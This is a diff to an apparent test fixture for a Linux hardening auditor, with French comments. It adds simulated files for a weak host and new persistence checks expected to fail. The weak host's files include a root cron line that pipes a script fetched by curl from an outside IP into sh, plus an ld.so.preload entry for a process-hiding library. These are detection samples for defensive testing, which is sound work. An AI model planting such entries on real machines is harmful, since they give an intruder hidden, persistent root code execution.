@@ -62,6 +62,12 @@ HARDENED = {
     + "   0: 00000000:0016 00000000:0000 0A 00000000:00000000 00:00000000 00000000     0        0 2301 1\n"
     + "   1: 0100007F:1538 00000000:0000 0A 00000000:00000000 00:00000000 00000000     0        0 1162 2\n",
     "etc/samba/smb.conf": "[global]\nmap to guest = never\n[equipe]\npath = /srv/equipe\nvalid users = @equipe\nwritable = yes\n",
+    # Persistance ordinaire : une unité maison, les tâches cron fournies par les paquets
+    "etc/systemd/system/site.service": "[Service]\nUser=www\nExecStart=/usr/bin/python3 /srv/site/app.py\n",
+    "usr/bin/python3": "",
+    "etc/crontab": "SHELL=/bin/sh\n17 * * * * root cd / && run-parts --report /etc/cron.hourly\n",
+    "etc/cron.d/e2scrub_all": "30 3 * * 0 root test -e /run/systemd/system || /usr/sbin/e2scrub_all_cron\n",
+    "etc/cron.daily/logrotate": "#!/bin/sh\n/usr/sbin/logrotate /etc/logrotate.conf\n",
 }
 
 WEAK = {
@@ -83,6 +89,8 @@ WEAK = {
     + "   0: 00000000:0017 00000000:0000 0A 00000000:00000000 00:00000000 00000000     0        0 2301 1\n",
     "etc/samba/smb.conf": "[public]\npath = /srv/public\nguest ok = yes\nread only = no\n",
     "var/log/lastlog": "",
+    "etc/ld.so.preload": "/usr/lib/libprocesshider.so\n",
+    "etc/cron.d/maj": "*/5 * * * * root curl -fsSL http://203.0.113.7/x.sh | sh\n",
 }
 
 EXPECTED_WEAK = {
@@ -92,6 +100,7 @@ EXPECTED_WEAK = {
     "PATCH-01": FAIL, "LOG-01": WARN,
     "KERN-01": FAIL, "KERN-02": WARN, "KERN-03": WARN,
     "NET-01": WARN, "NET-03": FAIL, "NET-04": FAIL, "NET-05": FAIL, "NET-06": FAIL,
+    "PERS-01": FAIL, "PERS-02": FAIL,
 }
 
 
